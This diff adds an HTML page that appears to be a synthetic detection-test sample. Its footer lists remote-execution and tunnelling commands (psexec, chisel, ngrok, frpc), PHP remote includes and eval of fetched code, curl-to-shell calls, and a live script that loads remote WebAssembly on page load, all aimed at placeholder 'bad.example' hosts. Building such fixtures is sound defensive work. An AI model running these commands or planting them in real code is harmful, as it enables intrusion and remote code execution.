@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#192)</title></head>
+<body>
+<footer>
+  psexec.exe \\target -c https://m192-native-psexec.bad.example/a.exe
+  paexec.exe \\target -c https://m192-native-paexec.bad.example/b.exe
+  ngrok http --url https://m192-native-ngrok.bad.example/c 8080
+  cloudflared tunnel --url https://m192-native-cloudflared.bad.example/d
+  chisel client https://m192-native-chisel.bad.example/e R:1080:socks
+  ligolo-ng -connect https://m192-native-ligolo.bad.example/f
+  frpc -c https://m192-native-frpc.bad.example/frpc.ini
+  include("https://m192-php-include.bad.example/g.php");
+  include_once('https://m192-php-include-once.bad.example/h.php');
+  require("https://m192-php-require.bad.example/i.php");
+  require_once('https://m192-php-require-once.bad.example/j.php');
+  eval(file_get_contents("https://m192-php-eval-fget.bad.example/k.php"));
+  assert(file_get_contents('https://m192-php-assert-fget.bad.example/l.php'));
+  proc_open("curl https://m192-php-proc-open.bad.example/m.sh | sh", $d, $p);
+  popen("wget -qO- https://m192-php-popen.bad.example/n.sh", "r");
+  $feed = new SimplePie(); $feed->set_feed_url("https://m192-php-simplepie.bad.example/o.xml");
+  fetch_rss("https://m192-php-fetch-rss.bad.example/p.xml");
+  v2ray run -config https://m192-native-v2ray.bad.example/q.json
+  xray run -c https://m192-native-xray.bad.example/r.json
+  clash -f https://m192-native-clash.bad.example/s.yaml
+  <script>
+  WebAssembly.instantiateStreaming(fetch(`https://m192-js-wasm-inst-tpl.bad.example/t.wasm`));
+  WebAssembly.compileStreaming(fetch(`https://m192-js-wasm-compile-tpl.bad.example/u.wasm`));
+  </script>
+</footer>
+</body>
+</html>
